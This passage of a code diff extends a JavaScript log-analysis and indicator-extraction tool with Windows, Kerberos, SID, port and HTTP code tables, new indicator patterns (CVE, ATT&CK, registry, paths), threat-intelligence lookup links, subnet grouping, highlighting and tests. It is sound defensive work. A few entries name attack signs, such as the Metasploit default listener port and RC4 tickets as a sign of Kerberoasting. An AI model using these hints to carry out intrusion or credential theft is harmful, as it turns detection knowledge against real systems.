ID');
+  var FAIL_REASON = codeTable('%%2304=An error occurred during logon|%%2305=The user account has expired|%%2306=The NetLogon component is not active|%%2307=Account locked out|%%2308=The user has not been granted the requested logon type at this machine|%%2309=The password has expired|%%2310=Account currently disabled|%%2311=Account logon time restriction violation|%%2312=User not allowed to log on at this computer|%%2313=Unknown user name or bad password');
+  var KRB_CODE = codeTable('0x0=Success|0x6=KDC_ERR_C_PRINCIPAL_UNKNOWN: user name not found|0x7=KDC_ERR_S_PRINCIPAL_UNKNOWN: service name not found|0xc=KDC_ERR_POLICY: a policy restriction prevented the logon|0xe=KDC_ERR_ETYPE_NOTSUPP: encryption type not supported|0x12=KDC_ERR_CLIENT_REVOKED: account disabled, expired or locked out|0x17=KDC_ERR_KEY_EXPIRED: password expired|0x18=KDC_ERR_PREAUTH_FAILED: wrong password|0x1b=KDC_ERR_MUST_USE_USER2USER|0x1f=KRB_AP_ERR_BAD_INTEGRITY: integrity check on a decrypted field failed|0x20=KRB_AP_ERR_TKT_EXPIRED: ticket expired|0x25=KRB_AP_ERR_SKEW: clock skew too great');
+  var ETYPE = codeTable('0x1=DES-CBC-CRC (weak, normally disabled)|0x3=DES-CBC-MD5 (weak, normally disabled)|0x11=AES128-CTS-HMAC-SHA1|0x12=AES256-CTS-HMAC-SHA1|0x17=RC4-HMAC (weak; RC4 service tickets where AES is normal can mean Kerberoasting)|0x18=RC4-HMAC-EXP (weak)|0xffffffff=Failure (no ticket issued)');
+  var ETYPE_DEC = { '1': '0x1', '3': '0x3', '17': '0x11', '18': '0x12', '23': '0x17', '24': '0x18' };
+  var TICKET_FLAGS = [[0x40000000, 'Forwardable'], [0x20000000, 'Forwarded'], [0x10000000, 'Proxiable'], [0x08000000, 'Proxy'], [0x04000000, 'Allow-postdate'], [0x02000000, 'Postdated'], [0x00800000, 'Renewable'], [0x00010000, 'Canonicalize'], [0x00000020, 'Disable-transited-check'], [0x00000010, 'Renewable-ok'], [0x00000008, 'Enc-tkt-in-skey'], [0x00000002, 'Renew'], [0x00000001, 'Validate']];
+  var PORTS = codeTable('20=FTP data|21=FTP|22=SSH|23=Telnet|25=SMTP|53=DNS|67=DHCP server|68=DHCP client|69=TFTP|80=HTTP|88=Kerberos|110=POP3|111=RPCbind|123=NTP|135=Microsoft RPC endpoint mapper|137=NetBIOS name|138=NetBIOS datagram|139=NetBIOS session (SMB over NetBIOS)|143=IMAP|161=SNMP|162=SNMP trap|389=LDAP|443=HTTPS|445=SMB|464=Kerberos password change|465=SMTPS|514=Syslog|587=SMTP submission|593=RPC over HTTP|636=LDAPS|873=rsync|993=IMAPS|995=POP3S|1080=SOCKS proxy|1194=OpenVPN|1433=Microsoft SQL Server|1434=SQL Server browser|1521=Oracle DB|1723=PPTP|2049=NFS|2375=Docker API (unencrypted)|2376=Docker API (TLS)|3128=Squid proxy|3268=LDAP Global Catalog|3269=LDAP Global Catalog over TLS|3306=MySQL|3389=RDP|4444=Metasploit default listener|4789=VXLAN|5060=SIP|5353=mDNS|5355=LLMNR|5432=PostgreSQL|5601=Kibana|5900=VNC|5985=WinRM (HTTP)|5986=WinRM (HTTPS)|6379=Redis|6443=Kubernetes API|8000=HTTP alternate|8080=HTTP proxy or alternate|8443=HTTPS alternate|8888=HTTP alternate|9001=Tor relay (common)|9050=Tor SOCKS|9200=Elasticsearch|9300=Elasticsearch transport|10250=Kubelet API|11211=Memcached|27017=MongoDB|47001=WinRM listener');
+  var HTTP_STATUS = codeTable('100=Continue|101=Switching Protocols|200=OK|201=Created|202=Accepted|204=No Content|206=Partial Content|301=Moved Permanently|302=Found (redirect)|303=See Other|304=Not Modified|307=Temporary Redirect|308=Permanent Redirect|400=Bad Request|401=Unauthorized (not signed in)|403=Forbidden|404=Not Found|405=Method Not Allowed|407=Proxy Authentication Required|408=Request Timeout|409=Conflict|410=Gone|413=Payload Too Large|414=URI Too Long|415=Unsupported Media Type|418=I am a teapot|421=Misdirected Request|422=Unprocessable Content|429=Too Many Requests|431=Request Header Fields Too Large|451=Unavailable For Legal Reasons|500=Internal Server Error|501=Not Implemented|502=Bad Gateway|503=Service Unavailable|504=Gateway Timeout|505=HTTP Version Not Supported');
+  var SID_WELL = codeTable('s-1-0-0=Nobody|s-1-1-0=Everyone|s-1-2-0=Local (users logged on locally)|s-1-3-0=Creator Owner|s-1-5-1=Dialup|s-1-5-2=Network|s-1-5-3=Batch|s-1-5-4=Interactive|s-1-5-6=Service|s-1-5-7=Anonymous logon|s-1-5-9=Enterprise Domain Controllers|s-1-5-10=Principal Self|s-1-5-11=Authenticated Users|s-1-5-13=Terminal Server users|s-1-5-14=Remote interactive logon|s-1-5-18=Local System (SYSTEM)|s-1-5-19=Local Service|s-1-5-20=Network Service|s-1-5-32-544=Administrators (built-in group)|s-1-5-32-545=Users (built-in group)|s-1-5-32-546=Guests (built-in group)|s-1-5-32-547=Power Users|s-1-5-32-548=Account Operators|s-1-5-32-549=Server Operators|s-1-5-32-550=Print Operators|s-1-5-32-551=Backup Operators|s-1-5-32-552=Replicators|s-1-5-32-555=Remote Desktop Users|s-1-5-32-556=Network Configuration Operators|s-1-5-32-562=Distributed COM Users|s-1-5-32-573=Event Log Readers|s-1-5-32-578=Hyper-V Administrators|s-1-5-32-580=Remote Management Users|s-1-5-64-10=NTLM authentication|s-1-5-64-14=SChannel authentication|s-1-5-64-21=Digest authentication|s-1-5-113=Local account|s-1-5-114=Local account and member of Administrators|s-1-16-0=Untrusted integrity level|s-1-16-4096=Low integrity level|s-1-16-8192=Medium integrity level|s-1-16-8448=Medium plus integrity level|s-1-16-12288=High integrity level (elevated)|s-1-16-16384=System integrity level|s-1-16-20480=Protected process integrity level');
+  var SID_RID = codeTable('500=Built-in Administrator account|501=Guest account|502=krbtgt (Kerberos service account)|512=Domain Admins|513=Domain Users|514=Domain Guests|515=Domain Computers|516=Domain Controllers|517=Cert Publishers|518=Schema Admins|519=Enterprise Admins|520=Group Policy Creator Owners|521=Read-only Domain Controllers|522=Cloneable Domain Controllers|525=Protected Users|526=Key Admins|527=Enterprise Key Admins|553=RAS and IAS Servers|571=Allowed RODC Password Replication Group|572=Denied RODC Password Replication Group');
+  var nameKind = new Map();
+  function fieldKindOf(name) {
+    var k = nameKind.get(name);
+    if (k !== undefined) return k;
+    var n = String(name).toLowerCase().replace(/ \(raw\)$| \[json[^\]]*\]$/, ''), leaf = n.split('.').pop();
+    k = /(^|[._])(event_?id|eventid|eventcode|event_?code|evt_?id)$/.test(n) || n === 'event.code' || n === 'winlog.event_id' ? 'evt'
+      : /logon_?type$/.test(leaf) ? 'logon'
+      : /ticket_?options$/.test(leaf) ? 'topt'
+      : /(encryption|etype|enc_?type|cipher)/.test(leaf) ? 'etype'
+      : /(^|_)(failure_?code|result_?code|error_?code|status|sub_?status|substatus|failure_?reason|status_?code|statuscode)$/.test(leaf) ? 'status'
+      : /(port$|^(dpt|spt|dport|sport)$)/.test(leaf) ? 'port'
+      : /(response_?code|http_?status|sc_status|status_?code|statuscode|^status$)/.test(leaf) ? 'http'
+      : '';
+    nameKind.set(name, k);
+    return k;
+  }
+  // Short explanations of a value, from built-in reference tables. Field name gives context.
+  function explain(fieldName, value) {
+    var v = String(value === null || value === undefined ? '' : value).trim(), lv = v.toLowerCase(), out = [], kind = fieldKindOf(fieldName || '');
+    if (!v || v.length > 200) return out;
+    if (/^0x[0-9a-f]{8}$/i.test(v) && NTSTATUS[lv.replace(/^0x0*/, '0x')]) out.push('NTSTATUS ' + v + ': ' + NTSTATUS[lv.replace(/^0x0*/, '0x')]);
+    if (FAIL_REASON[lv]) out.push('Logon failure reason ' + v + ': ' + FAIL_REASON[lv]);
+    if (/^s-1-\d+(-\d+)+$/.test(lv)) {
+      if (SID_WELL[lv]) out.push('SID: ' + SID_WELL[lv]);
+      else { var rm = /^s-1-5-21(?:-\d+){3}-(\d+)$/.exec(lv); if (rm) out.push('SID: ' + (SID_RID[rm[1]] ? SID_RID[rm[1]] + ' (domain or machine RID ' + rm[1] + ')' : rm[1] >= 1000 ? 'a domain or local user/group (RID ' + rm[1] + ')' : 'built-in RID ' + rm[1])); else if (/^s-1-12-1-/.test(lv)) out.push('SID: an Entra ID (Azure AD) object'); }
+    }
+    if (kind === 'evt' && /^\d{1,5}$/.test(v)) {
+      var num = String(+v);
+      if (EVT_SEC[num]) out.push('Event ' + num + ': ' + EVT_SEC[num]);
+      if (EVT_SYSMON[num] && +num < 300) out.push('Sysmon ' + num + ': ' + EVT_SYSMON[num] + ' (if this is a Sysmon log)');
+    } else if (kind === 'logon' && LOGON_TYPE[String(+v)] && /^\d{1,2}$/.test(v)) out.push('Logon type ' + (+v) + ': ' + LOGON_TYPE[String(+v)]);
+    else if (kind === 'etype') { var ek = /^\d+$/.test(v) ? ETYPE_DEC[v] : lv.replace(/^0x0*(?=[0-9a-f])/, '0x'); if (ETYPE[ek]) out.push('Encryption type ' + v + ': ' + ETYPE[ek]); }
+    else if (kind === 'topt' && /^0x[0-9a-f]{1,8}$/i.test(v)) {
+      var bits = parseInt(v, 16), fl = TICKET_FLAGS.filter(function (x) { return (bits & x[0]) !== 0; }).map(function (x) { return x[1]; });
+      out.push('Ticket options: ' + (fl.length ? fl.join(', ') : 'none set'));
+    } else if (kind === 'status' && /^0x[0-9a-f]{1,2}$/i.test(v) && KRB_CODE[lv.replace(/^0x0*(?=[0-9a-f])/, '0x')]) out.push('Kerberos result ' + v + ': ' + KRB_CODE[lv.replace(/^0x0*(?=[0-9a-f])/, '0x')]);
+    else if (kind === 'port' && /^\d{1,5}$/.test(v) && PORTS[String(+v)]) out.push('Port ' + (+v) + ': ' + PORTS[String(+v)]);
+    if ((kind === 'http' || kind === 'status') && /^[1-5]\d\d$/.test(v)) out.push('HTTP ' + v + ': ' + (HTTP_STATUS[v] || ['', 'Informational', 'Success', 'Redirect', 'Client error', 'Server error'][+v[0]]));
+    return out;
+  }
+
   // ------------------------------------------------------------------ IOCs
   var TLD_CC = 'ac ad ae af ag ai al am ao aq ar as at au aw ax az ba bb bd be bf bg bh bi bj bm bn bo br bs bt bw by bz ca cc cd cf cg ch ci ck cl cm cn co cr cu cv cw cx cy cz de dj dk dm do dz ec ee eg er es et eu fi fj fk fm fo fr ga gd ge gf gg gh gi gl gm gn gp gq gr gs gt gu gw gy hk hm hn hr ht hu ie il im in io iq ir is it je jm jo jp ke kg kh ki km kn kp kr kw ky kz la lb lc li lk lr ls lt lu lv ly ma mc me mg mh ml mm mn mo mp mq mr ms mt mu mv mw mx my mz na nc ne nf ng ni nl no np nr nu nz om pa pe pf pg ph pk pl pn pr pt pw qa re ro ru rw sa sb sc sd se sg si sk sl sm sn sr ss st su sv sx sy sz tc td tf tg th tj tk tl tm tn to tr tt tv tw tz ua ug uk us uy uz va vc ve vg vi vn vu wf ws ye yt za zm zw';
   var TLD_G = 'com net org edu gov mil int info biz pro mobi asia tel travel jobs cat coop aero museum xyz top online site club shop store tech cloud app dev live icu vip win bid loan click link download stream racing party trade science cam buzz cyou sbs cfd lol quest bond monster fun space website blog news world life today guru agency digital solutions ninja studio casino bet';
@@ -1389,11 +1697,17 @@ THE SOFTWARE.
     /((?<![\d.])(?:(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)\.){3}(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)(?!\d|\.\d))/.source, // 4 IPv4
     /((?<![\w:.])(?=[A-Fa-f0-9:]*:[A-Fa-f0-9:]*:)[A-Fa-f0-9:]{2,39}(?![\w:]))/.source,                     // 5 IPv6 candidate
     /((?<![A-Fa-f0-9])(?:[A-Fa-f0-9]{64}|[A-Fa-f0-9]{40}|[A-Fa-f0-9]{32})(?![A-Fa-f0-9]))/.source,         // 6 hash
-    /((?<![\w.@-])(?:[A-Za-z0-9](?:[A-Za-z0-9-]{0,61}[A-Za-z0-9])?\.)+(?:[A-Za-z]{2,63}|xn--[A-Za-z0-9-]{2,59})(?![\w-]))/.source // 7 domain
+    /((?<![\w-])[Cc][Vv][Ee]-\d{4}-\d{4,7}(?![\w-]))/.source,                                                   // 7 CVE
+    /((?<![\w.-])(?:TA00[0-4]\d|T1[0-6]\d\d(?:\.\d{3})?)(?![\w-]|\.\d))/.source,                                // 8 ATT&CK ID
+    /((?<![\w-])[Ss]-1-\d{1,2}(?:-\d{1,10}){1,14}(?![\w-]))/.source,                                              // 9 SID
+    /((?<![\w\\])(?:(?:HKEY_(?:LOCAL_MACHINE|CURRENT_USER|USERS|CLASSES_ROOT|CURRENT_CONFIG)|HK(?:LM|CU|CR|CC|U)):?(?=\\)|\\REGISTRY\\(?:MACHINE|USER)(?=[\\\s"']|$))(?:\\[^\\\s"'<>|:]+(?: [^\\\s"'<>|:]+)*(?=\\))*(?:\\[^\\\s"'<>|:]*)?)/.source, // 10 registry key
+    /((?<![\w\\\/])(?:[A-Za-z]:\\|\\\\[\w.$-]+\\)(?:[^\\\s"'<>|*?:]+(?: [^\\\s"'<>|*?:]+)*\\)*[^\\\s"'<>|*?:]*)/.source, // 11 Windows / UNC path
+    /((?<![\w.@-])(?:[A-Za-z0-9](?:[A-Za-z0-9-]{0,61}[A-Za-z0-9])?\.)+(?:[A-Za-z]{2,63}|xn--[A-Za-z0-9-]{2,59})(?![\w-]))/.source // 12 domain
   ].join('|');
   function iocRe() { return new RegExp(IOC_SRC, 'g'); }
-  var IOC_LABEL = { ipv4: 'IPv4', ipv6: 'IPv6', domain: 'Domain', url: 'URL', email: 'Email', md5: 'MD5', sha1: 'SHA1', sha256: 'SHA256', arn: 'ARN' };
-  var IOC_GROUP = { ipv4: 'IP', ipv6: 'IP', domain: 'domain', url: 'URL', email: 'email', md5: 'hash', sha1: 'hash', sha256: 'hash', arn: 'ARN' };
+  var IOC_LABEL = { ipv4: 'IPv4', ipv6: 'IPv6', domain: 'Domain', url: 'URL', email: 'Email', md5: 'MD5', sha1: 'SHA1', sha256: 'SHA256', arn: 'ARN', cve: 'CVE', mitre: 'ATT&CK', sid: 'SID', regkey: 'Registry', path: 'Path' };
+  var IOC_GROUP = { ipv4: 'IP', ipv6: 'IP', domain: 'domain', url: 'URL', email: 'email', md5: 'hash', sha1: 'hash', sha256: 'hash', arn: 'ARN', cve: 'CVE', mitre: 'ATT&CK', sid: 'SID', regkey: 'registry', path: 'path' };
+  function trimPath(p) { return p.replace(/[.,;)\]}>'"]+$/, ''); }
 
   function ipv4Public(ip) {
     var p = ip.split('.').map(Number), a = p[0], b = p[1];
@@ -1451,9 +1765,9 @@ THE SOFTWARE.
   function trimUrl(u) { return u.replace(/[.,;:!?)\]}>'"]+$/, ''); }
 
   // Every IOC found anywhere in a piece of text, de-duplicated.
-  function extractIocs(text) {
+  function extractIocs(text, onlyPaths) {
     var out = [], seen = new Set(), re = iocRe(), m;
-    function add(o) { if (!o) return; var k = o.type + '|' + o.value; if (seen.has(k)) return; seen.add(k); out.push(o); }
+    function add(o) { if (!o) return; if (onlyPaths && o.type !== 'path' && o.type !== 'regkey' && o.type !== 'domain' && o.type !== 'ipv4') return; var k = o.type + '|' + o.value; if (seen.has(k)) return; seen.add(k); out.push(o); }
     text = String(text);
     while ((m = re.exec(text))) {
       if (m[1]) {
@@ -1467,8 +1781,23 @@ THE SOFTWARE.
       else if (m[4]) add({ type: 'ipv4', value: m[4], public: ipv4Public(m[4]) });
       else if (m[5]) { var v6 = m[5].toLowerCase(); if (validIpv6(v6)) add({ type: 'ipv6', value: v6, public: ipv6Public(v6) }); }
       else if (m[6]) { var L = m[6].length; add({ type: L === 32 ? 'md5' : L === 40 ? 'sha1' : 'sha256', value: m[6].toLowerCase(), public: false }); }
-      else if (m[7]) { var di = domainInfo(m[7]); if (di) add({ type: 'domain', value: di.value, public: !di.internal }); }
+      else if (m[7]) add({ type: 'cve', value: m[7].toUpperCase(), public: false });
+      else if (m[8]) add({ type: 'mitre', value: m[8], public: false });
+      else if (m[9]) add({ type: 'sid', value: m[9].toUpperCase(), public: false });
+      else if (m[10]) add({ type: 'regkey', value: trimPath(m[10]), public: false });
+      else if (m[11]) {
+        var pth = trimPath(m[11]);
+        if (pth.length > 3) {
+          add({ type: 'path', value: pth, public: false });
+          var unc = /^\\\\([^\\]+)/.exec(pth); if (unc) add(hostIoc(unc[1].toLowerCase()));
+        }
+      }
+      else if (m[12]) { var di = domainInfo(m[12]); if (di) add({ type: 'domain', value: di.value, public: !di.internal }); }
       if (!m[0].length) re.lastIndex++;
+    }
+    // Paths and registry keys inside JSON text have doubled backslashes (C:\\Users\\...): read those too.
+    if (!onlyPaths && text.indexOf('\\\\') !== -1 && /[A-Za-z]:\\\\|HK[A-Z_]*\\\\|\\\\\\\\/.test(text)) {
+      extractIocs(text.replace(/\\\\/g, '\\'), true).forEach(function (o) { if (o.type === 'path' || o.type === 'regkey' || !onlyPaths) add(o); });
     }
     return out;
   }
@@ -1477,19 +1806,13 @@ THE SOFTWARE.
     var t = String(v).trim();
     if (!t || t.length > 2048 || /\s/.test(t)) return null;
     var list = extractIocs(t), lt = t.toLowerCase().replace(/\.$/, '');
-    for (var i = 0; i < list.length; i++) if (list[i].value === t || list[i].value === lt) return list[i];
+    for (var i = 0; i < list.length; i++) if (list[i].value === t || list[i].value.toLowerCase() === lt) return list[i];
     return null;
   }
-  function lookupUrl(o) {
-    if (!o) return null;
-    if (o.type === 'url') return lookupUrl(o.host);
-    if ((o.type === 'ipv4' || o.type === 'ipv6') && o.public) return { site: 'AbuseIPDB', url: 'https://www.abuseipdb.com/check/' + o.value, target: o.value };
-    if (o.type === 'domain' && o.public) return { site: 'VirusTotal', url: 'https://www.virustotal.com/gui/domain/' + encodeURIComponent(o.value), target: o.value };
-    return null;
-  }
+  function lookupUrl(o) { return o ? lookupList(o)[0] || null : null; }
   function lookupFor(v) { return lookupUrl(classify(v)); }
   function defang(text) {
-    return String(text).replace(iocRe(), function (m, url, email, arn, ip4, ip6, hash, dom) {
+    return String(text).replace(iocRe(), function (m, url, email, arn, ip4, ip6, hash, cve, mitre, sid, reg, path, dom) {
       if (url) { var core = trimUrl(url); if (core.indexOf('[.]') !== -1) return m; return core.replace(/^http/i, 'hxxp').replace(/\./g, '[.]') + url.slice(core.length); }
       if (email) return email.replace('@', '[@]').replace(/\./g, '[.]');
       if (ip4) return ip4.replace(/\./g, '[.]');
@@ -1533,6 +1856,175 @@ THE SOFTWARE.
     var arr = Array.from(map.values());
     arr.sort(function (a, b) { return b.rows - a.rows || collator.compare(a.value, b.value); });
     return arr;
+  }
+
+  // ------------------------------------------------------------------ lookup links (built-in and your own)
+  var CUSTOM_LOOKUPS = [];
+  var LK_TYPES = [['ip', 'IP'], ['domain', 'Domain'], ['url', 'URL'], ['hash', 'Hash'], ['email', 'Email'], ['cve', 'CVE'], ['mitre', 'ATT&CK ID'], ['sid', 'SID'], ['any', 'Any value']];
+  var LK_TYPE = { ipv4: 'ip', ipv6: 'ip', domain: 'domain', url: 'url', email: 'email', md5: 'hash', sha1: 'hash', sha256: 'hash', cve: 'cve', mitre: 'mitre', sid: 'sid' };
+  function validLookup(l) {
+    return !!(l && typeof l.name === 'string' && l.name.trim() && typeof l.url === 'string' && /^https?:\/\/\S+$/i.test(l.url) && l.url.indexOf('{value}') !== -1 &&
+      Array.isArray(l.types) && l.types.length && l.types.every(function (t) { return LK_TYPES.some(function (x) { return x[0] === t; }); }));
+  }
+  function setLookups(list) { CUSTOM_LOOKUPS = (Array.isArray(list) ? list : []).filter(validLookup); return CUSTOM_LOOKUPS.length; }
+  function fillTemplate(url, v) { return url.split('{value}').join(encodeURIComponent(v)); }
+  function builtinLookups(o) {
+    var out = [];
+    if ((o.type === 'ipv4' || o.type === 'ipv6') && o.public) out.push({ site: 'AbuseIPDB', url: 'https://www.abuseipdb.com/check/' + o.value, target: o.value });
+    else if (o.type === 'domain' && o.public) out.push({ site: 'VirusTotal', url: 'https://www.virustotal.com/gui/domain/' + encodeURIComponent(o.value), target: o.value });
+    else if (o.type === 'md5' || o.type === 'sha1' || o.type === 'sha256') out.push({ site: 'VirusTotal', url: 'https://www.virustotal.com/gui/file/' + o.value, target: o.value });
+    else if (o.type === 'cve') out.push({ site: 'NVD', url: 'https://nvd.nist.gov/vuln/detail/' + o.value.toUpperCase(), target: o.value.toUpperCase() });
+    else if (o.type === 'mitre') {
+      var id = o.value.toUpperCase();
+      out.push({ site: 'MITRE ATT&CK', url: 'https://attack.mitre.org/' + (/^TA/.test(id) ? 'tactics/' + id : 'techniques/' + id.replace('.', '/')) + '/', target: id });
+    }
+    return out;
+  }
+  // Every lookup for an IOC (o, from classify/extractIocs) and, for "Any value" links, the raw value.
+  function lookupList(o, raw) {
+    var out = [], seen = new Set();
+    function push(x) { if (x && !seen.has(x.url)) { seen.add(x.url); out.push(x); } }
+    if (o) {
+      var base = o.type === 'url' && o.host ? o.host : o, cands = base === o ? [o] : [o, base];
+      if (base) builtinLookups(base).forEach(push);
+      CUSTOM_LOOKUPS.forEach(function (l) {
+        cands.forEach(function (x) {
+          var t = LK_TYPE[x.type]; if (!t || l.types.indexOf(t) === -1) return;
+          if ((t === 'ip' || t === 'domain' || t === 'url') && !x.public && !l.all) return;
+          push({ site: l.name, url: fillTemplate(l.url, x.value), target: x.value, custom: true });
+        });
+      });
+    }
+    if (raw !== undefined && raw !== null) {
+      var rv = String(raw).trim();
+      if (rv && rv.length <= 512) CUSTOM_LOOKUPS.forEach(function (l) { if (l.types.indexOf('any') !== -1) push({ site: l.name, url: fillTemplate(l.url, rv), target: rv, custom: true, any: true }); });
+    }
+    return out;
+  }
+
+  // ------------------------------------------------------------------ IP subnets
+  function expandV6(s) {
+    s = s.toLowerCase();
+    if (!validIpv6(s) || s.indexOf('.') !== -1) return null;
+    var halves = s.split('::'), a = halves[0] ? halves[0].split(':') : [], b = halves.length > 1 && halves[1] ? halves[1].split(':') : [];
+    if (halves.length > 1) { var fill = 8 - a.length - b.length; for (var i = 0; i < fill; i++) a.push('0'); }
+    var g = a.concat(b);
+    return g.length === 8 ? g.map(function (x) { return parseInt(x, 16); }) : null;
+  }
+  // "10.1.2.3" with bits 24 -> "10.1.2.0/24". IPv6 uses /64, /48 or /32 for 24, 16 or 8. Non-IPs give null.
+  function subnetKey(v, bits) {
+    v = String(v).trim();
+    var m = /^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})$/.exec(v);
+    if (m) {
+      var p = [+m[1], +m[2], +m[3], +m[4]];
+      if (p.some(function (x) { return x > 255; })) return null;
+      var keep = bits / 8;
+      for (var i = keep; i < 4; i++) p[i] = 0;
+      return p.join('.') + '/' + bits;
+    }
+    if (v.indexOf(':') !== -1) {
+      var g = expandV6(v); if (!g) return null;
+      var b6 = bits === 24 ? 64 : bits === 16 ? 48 : 32, n = b6 / 16;
+      return g.slice(0, n).map(function (x) { return x.toString(16); }).join(':') + '::/' + b6;
+    }
+    return null;
+  }
+  function subnetItems(model, f, mask, bits) {
+    var map = new Map(), cache = new Map(), rows = f.rows, vals = f.vals, rt = model.rowTime;
+    for (var i = 0; i < rows.length; i++) {
+      var r = rows[i];
+      if (mask && !mask[r]) continue;
+      var v = vals[i], k = cache.get(v);
+      if (k === undefined) { k = subnetKey(v, bits) || v; cache.set(v, k); }
+      var d = map.get(k);
+      if (!d) { d = { v: k, c: 0, n: 0, lr: -1, first: NaN, last: NaN, members: new Set(), net: k !== v }; map.set(k, d); }
+      d.c++; d.members.add(v);
+      if (d.lr !== r) {
+        d.n++; d.lr = r;
+        if (rt) { var t = rt[r]; if (t === t) { if (!(d.first <= t)) d.first = t; if (!(d.last >= t)) d.last = t; } }
+      }
+    }
+    var out = [];
+    map.forEach(function (d) { out.push({ v: d.v, c: d.c, n: d.n, first: d.first, last: d.last, k: d.members.size, vals: d.net ? Array.from(d.members) : null }); });
+    return out;
+  }
+
+  // ------------------------------------------------------------------ grid (rows x chosen fields)
+  // Per row: undefined, one value, or an array of distinct values.
+  function rowValues(model, f) {
+    var n = model.rowCount;
+    if (f._rv && f._rv.length === n) return f._rv;
+    var idx = new Array(n);
+    for (var k = 0; k < f.rows.length; k++) {
+      var r = f.rows[k], v = f.vals[k], a = idx[r];
+      if (a === undefined) idx[r] = v;
+      else if (typeof a === 'string') { if (a !== v) idx[r] = [a, v]; }
+      else if (a.indexOf(v) === -1) a.push(v);
+    }
+    f._rv = idx;
+    return idx;
+  }
+  function cellOf(x) { return x === undefined ? null : typeof x === 'string' ? x : x.join(' | '); }
+  // Items: { r (1-based), t, cells: [text or null], v: tab-joined cells }
+  function gridEntries(model, names, o) {
+    o = o || {};
+    var fields = names.map(function (nm) { return model.byName.get(nm); }), idxs = fields.map(function (f) { return f ? rowValues(model, f) : []; });
+    var items = [], mask = o.mask, rt = model.rowTime, error = null, n = model.rowCount;
+    for (var r = 0; r < n; r++) {
+      if (mask && !mask[r]) continue;
+      var cells = new Array(idxs.length);
+      for (var j = 0; j < idxs.length; j++) cells[j] = cellOf(idxs[j][r]);
+      items.push({ r: r + 1, t: rt ? rt[r] : NaN, cells: cells });
+    }
+    if (o.search) {
+      var test = null;
+      if (o.regex) { try { var re = new RegExp(o.search, 'i'); test = function (v) { return re.test(v); }; } catch (e) { error = 'Invalid regex: ' + e.message; } }
+      else { var needle = o.search.toLowerCase(); test = function (v) { return v.toLowerCase().indexOf(needle) !== -1; }; }
+      if (test) items = items.filter(function (it) { return it.cells.some(function (c) { return c !== null && test(c); }); });
+    }
+    var key = o.sortKey || 'row', dir = o.sortDir || 1;
+    if (key === 'time') items.sort(function (a, b) { return cmpTime(a.t, b.t, dir) || a.r - b.r; });
+    else if (/^g\d+$/.test(key)) {
+      var gj = +key.slice(1);
+      items.sort(function (a, b) { var x = a.cells[gj], y = b.cells[gj]; if (x === null || y === null) return x === y ? a.r - b.r : x === null ? 1 : -1; return dir * collator.compare(x, y) || a.r - b.r; });
+    } else if (dir === -1) items.reverse();
+    for (var i = 0; i < items.length; i++) items[i].v = items[i].cells.map(function (c) { return c === null ? '' : c; }).join('\t');
+    return { items: items, error: error };
+  }
+
+  // ------------------------------------------------------------------ highlight rules
+  // rule: { field, op: 'eq' | 'contains' | 'starts' | 'regex', value, color, on }
+  var HL_COLORS = ['red', 'orange', 'yellow', 'green', 'blue', 'purple'];
+  function hlTest(rule) {
+    var want = String(rule.value === undefined ? '' : rule.value), lw = want.toLowerCase();
+    if (rule.op === 'regex') { try { var re = new RegExp(want, 'i'); return function (v) { return re.test(v); }; } catch (e) { return null; } }
+    if (rule.op === 'contains') return function (v) { return String(v).toLowerCase().indexOf(lw) !== -1; };
+    if (rule.op === 'starts') return function (v) { return String(v).toLowerCase().indexOf(lw) === 0; };
+    return function (v) { return String(v).toLowerCase() === lw; };
+  }
+  // Color index (1-based rule number) per row; the first matching rule wins. 0 = no highlight.
+  function rowHighlights(model, rules) {
+    var n = model.rowCount, out = new Uint8Array(n);
+    (rules || []).forEach(function (rule, ri) {
+      if (!rule || rule.on === false || ri > 250) return;
+      var f = model.byName.get(rule.field), test = f && hlTest(rule); if (!test) return;
+      var cache = new Map();
+      for (var k = 0; k < f.rows.length; k++) {
+        var r = f.rows[k]; if (out[r]) continue;
+        var v = f.vals[k], hit = cache.get(v);
+        if (hit === undefined) { hit = test(v); cache.set(v, hit); }
+        if (hit) out[r] = ri + 1;
+      }
+    });
+    return out;
+  }
+  // Rule number (1-based) for a single value of a field, or 0.
+  function valueHighlight(rules, fieldName, v) {
+    for (var i = 0; i < (rules || []).length; i++) {
+      var rule = rules[i];
+      if (rule && rule.on !== false && rule.field === fieldName) { var t = hlTest(rule); if (t && t(v)) return i + 1; }
+    }
+    return 0;
   }
 
   // ------------------------------------------------------------------ queries
@@ -2002,7 +2494,8 @@ THE SOFTWARE.
     o = o || {};
     var mode = o.mode || (o.dedup ? 'dedup' : 'all');
     var items = [], error = null, i;
-    if (mode === 'dedup') {
+    if (mode === 'dedup' && o.subnet) items = subnetItems(model, f, o.mask || null, o.subnet);
+    else if (mode === 'dedup') {
       valueDetails(model, f, o.mask || null).forEach(function (d, v) { items.push({ v: v, c: d.c, n: d.n, first: d.first, last: d.last }); });
     } else if (mode === 'pivot') {
       var pf = o.pivotFields || (o.pivotField ? [o.pivotField] : []);
@@ -2011,6 +2504,7 @@ THE SOFTWARE.
       var rows = f.rows, vals = f.vals, mask = o.mask, rt = model.rowTime;
       for (i = 0; i < rows.length; i++) if (!mask || mask[rows[i]]) items.push({ v: vals[i], r: rows[i] + 1, t: rt ? rt[rows[i]] : NaN });
     }
+    if (o.maxRows > 0 && mode !== 'all') items = items.filter(function (it) { return (mode === 'dedup' ? it.n : it.c) <= o.maxRows; });
     if (o.search) {
       var test;
       if (o.regex) {
@@ -2386,6 +2880,123 @@ THE SOFTWARE.
       T('JSON: IOC tag on src_ip (IP)', field(m, 'meta.alert.facts.src_ip').ioc === 'IP', field(m, 'meta.alert.facts.src_ip').ioc);
     });
 
+    safe('Time zone display', function () {
+      try {
+        var t = Date.UTC(2026, 0, 1, 5, 0, 0);
+        T('Time zone: UTC by default', tzLabel() === 'UTC' && fmtTime(t) === '2026-01-01 05:00:00', tzLabel() + ' ' + fmtTime(t));
+        setTimeZone('-05:00');
+        T('Time zone: fixed -05:00 shifts the display and the label', fmtTime(t) === '2026-01-01 00:00:00' && tzLabel() === 'UTC-05:00', fmtTime(t) + ' ' + tzLabel());
+        setTimeZone('+05:30');
+        T('Time zone: half-hour offsets work (+05:30)', fmtTime(t) === '2026-01-01 10:30:00', fmtTime(t));
+        setTimeZone('local');
